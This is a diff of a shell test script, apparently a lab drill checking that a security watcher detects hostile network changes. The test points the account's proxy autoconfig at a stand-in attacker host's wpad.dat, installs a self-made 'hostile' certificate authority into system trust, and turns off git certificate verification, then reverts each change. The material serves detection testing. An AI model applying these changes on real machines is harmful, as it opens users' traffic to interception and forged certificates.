@@ -382,42 +382,28 @@ if [[ -x /usr/libexec/amethystora-network-check ]]; then
 else
     skip "no ame security network check in this image"
 fi
-if [[ -x /usr/libexec/amethystora-security-reader.d/net-proxy ]]; then
-    systemctl start amethystora-security-watch.service
-    since
-    in_session "gsettings set org.gnome.system.proxy autoconfig-url http://${ATTACKER}/wpad.dat
-        gsettings set org.gnome.system.proxy mode auto"
-    systemctl start amethystora-security-watch.service
-    speaks "a proxy set on the account" 30 net-proxy ""
-    in_session 'gsettings reset org.gnome.system.proxy mode; gsettings reset org.gnome.system.proxy autoconfig-url'
-else
-    skip "no proxy reader in this image"
-fi
-
-# --- What the machine itself trusts --------------------------------------------------------------------------
-if [[ -x /usr/libexec/amethystora-security-reader.d/net-trust ]]; then
-    systemctl start amethystora-security-watch.service
-    since
-    openssl req -x509 -newkey rsa:2048 -nodes -days 2 -subj "/CN=vmlab hostile CA" \
-        -addext basicConstraints=critical,CA:TRUE -keyout "${DIR}/ca.key" -out "${ANCHOR}" 2>/dev/null
-    update-ca-trust
-    systemctl start amethystora-security-watch.service
-    speaks "an added certificate authority" 30 net-trust ""
-    rm -f "${ANCHOR}"
-    update-ca-trust
-else
-    skip "no trust reader in this image"
-fi
-if [[ -x /usr/libexec/amethystora-security-reader.d/net-checks ]]; then
-    systemctl start amethystora-security-watch.service
-    since
-    as_user 'git config --global http.sslVerify false'
-    systemctl start amethystora-security-watch.service
-    speaks "a tool told to skip certificate checks" 30 net-checks ""
-    as_user 'git config --global --unset http.sslVerify'
-else
-    skip "no certificate-check reader in this image"
-fi
+# --- What the watcher reads: the account's proxy, and what the machine itself trusts ----------------------------
+# One pass before and one after all three: a full pass takes minutes on a busy machine
+READERS=/usr/libexec/amethystora-security-reader.d
+[[ -x "${READERS}/net-proxy" ]] || skip "no proxy reader in this image"
+[[ -x "${READERS}/net-trust" ]] || skip "no trust reader in this image"
+[[ -x "${READERS}/net-checks" ]] || skip "no certificate-check reader in this image"
+systemctl start amethystora-security-watch.service
+since
+in_session "gsettings set org.gnome.system.proxy autoconfig-url http://${ATTACKER}/wpad.dat
+    gsettings set org.gnome.system.proxy mode auto"
+openssl req -x509 -newkey rsa:2048 -nodes -days 2 -subj "/CN=vmlab hostile CA" \
+    -addext basicConstraints=critical,CA:TRUE -keyout "${DIR}/ca.key" -out "${ANCHOR}" 2>/dev/null
+update-ca-trust
+as_user 'git config --global http.sslVerify false'
+systemctl start amethystora-security-watch.service
+[[ -x "${READERS}/net-proxy" ]] && speaks "a proxy set on the account" 30 net-proxy ""
+[[ -x "${READERS}/net-trust" ]] && speaks "an added certificate authority" 30 net-trust ""
+[[ -x "${READERS}/net-checks" ]] && speaks "a tool told to skip certificate checks" 30 net-checks ""
+in_session 'gsettings reset org.gnome.system.proxy mode; gsettings reset org.gnome.system.proxy autoconfig-url'
+rm -f "${ANCHOR}"
+update-ca-trust
+as_user 'git config --global --unset http.sslVerify'
 
 # --- The drill, as a person runs it --------------------------------------------------------------------------
 start_dnsmasq
